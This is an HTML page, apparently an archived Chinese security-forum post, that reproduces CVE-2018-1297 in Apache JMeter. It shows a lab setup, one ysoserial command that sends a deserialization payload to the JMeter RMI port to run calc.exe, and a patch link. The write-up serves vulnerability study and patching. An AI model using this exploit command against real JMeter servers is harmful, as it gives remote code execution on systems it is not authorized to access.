@@ -1,0 +1,165 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>CVE-2018-1297jmeter_RMI漏洞复现</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>CVE-2018-1297jmeter_RMI漏洞复现</h1>
+
+<div class="meta">
+
+作者：5ecurity
+
+<br>
+
+发布时间：2018-03-01 08:34:00
+
+<br>
+
+浏览：10135
+
+&nbsp;&nbsp;
+
+评论：27
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">CVE-2018-1297jmeter_RMI漏洞复现</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2018-03-01 08:34:00</span>
+<span class="meta_comments"><a href="articles-44416.html#comments">27</a></span>
+                        <span class="meta_author"><a href="members-profile-12025.html" title="5ecurity" rel="author" class="article-meta-data"><i class="fa fa-user"></i>5ecurity</a></span>
+                        <span class="meta_eyes">10135</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><p align="center"><font size="6">jmeter_RMI_CVE-2018-1297复现</font></p><br>
+<br>
+<strong><font size="4">1.1. 漏洞简介</font></strong><br>
+<br>
+Apache JMeter是美国阿帕奇（Apache）软件基金会的一套使用Java语言编写的用于压力测试和性能测试的开源软件。<br>
+Apache JMeter 2.x版本和3.x版本中存在安全漏洞。攻击者可利用该漏洞获取JMeterEngine的访问权限并发送未授权的代码。<br>
+<br>
+<strong><font size="4">1.2. 复现过程</font></strong><br>
+<br>
+目标环境：虚拟机windows server 2008 R2、 jre 1.8.0_66<br>
+IP: 192.168.153.132<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/18030108292027246d357614a2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/18030108292027246d357614a2.png" class="size-full visible animated" width="480px"></a></div><br>
+受影响版本为Apache JMeter 2.x版本和3.x ，这里选取了jmeter-2.13，JMeter历史版本下载地址为：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Farchive.apache.org%2Fdist%2Fjmeter%2Fbinaries%2F" target="_blank">http://archive.apache.org/dist/jmeter/binaries/</a><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/1803010829e5505ce0cf84127e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/1803010829e5505ce0cf84127e.png" class="size-full visible animated" width="480px"></a></div><br>
+运行jmeter-server.bat即可启动JMeter服务，RMI 1099端口同时已经开启：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/18030108300aa14532576916f9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/18030108300aa14532576916f9.png" class="size-full visible animated" width="480px"></a></div><br>
+使用ysoserial对目标发送具有指定payload的数据包：<div id="code0"><pre><code>java -cp ysoserial-0.0.5-SNAPSHOT-all.jar ysoserial.exploit.RMIRegistryExploit 192.168.153.132 1099 CommonsCollections1 "calc.exe"</code></pre></div>目标已经执行了calc.exe程序：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/1803010830a892a7ec468ab7e8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/1803010830a892a7ec468ab7e8.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong><font size="4">1.3. 漏洞修复</font></strong><br>
+目前厂商已发布升级补丁以修复漏洞，补丁获取链接：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fbz.apache.org%2Fbugzilla%2Fshow_bug.cgi%3Fid%3D62039" target="_blank">https://bz.apache.org/bugzilla/show_bug.cgi?id=62039</a><br>
+<br>
+<strong><font size="4">1.4. 参考链接</font></strong><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fmail-archives.apache.org%2Fmod_mbox%2Fwww-announce%2F201802.mbox%2F%253CCAH9fUpaNzk5am8oFe07RQ-kynCsQv54yB-uYs9bEnz7tbX-O7g%2540mail.gmail.com%253E" target="_blank">http://mail-archives.apache.org/mod_mbox/www-announce/201802.mbox/%3CCAH9fUpaNzk5am8oFe07RQ-kynCsQv54yB-uYs9bEnz7tbX-O7g%40mail.gmail.com%3E</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.cnnvd.org.cn%2Fweb%2Fxxk%2FldxqById.tag%3FCNNVD%3DCNNVD-201802-536" target="_blank">http://www.cnnvd.org.cn/web/xxk/ldxqById.tag?CNNVD=CNNVD-201802-536</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fbz.apache.org%2Fbugzilla%2Fshow_bug.cgi%3Fid%3D62039" target="_blank">https://bz.apache.org/bugzilla/show_bug.cgi?id=62039</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fcve.mitre.org%2Fcgi-bin%2Fcvename.cgi%3Fname%3DCVE-2018-1297" target="_blank">http://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2018-1297</a><br>
+<a href="https://github.com/frohoff/ysoserial" target="_blank">https://github.com/frohoff/ysoserial</a><br>
+<br>
+欢迎各位大佬关注小弟微信公众号“5ecurity”（非广告纯交流^_^）<br>
+TCV：10</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/20/25_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12025.html"><span>5ecurity</span></a><span class="posts">18篇文章</span><span class="posts">59篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
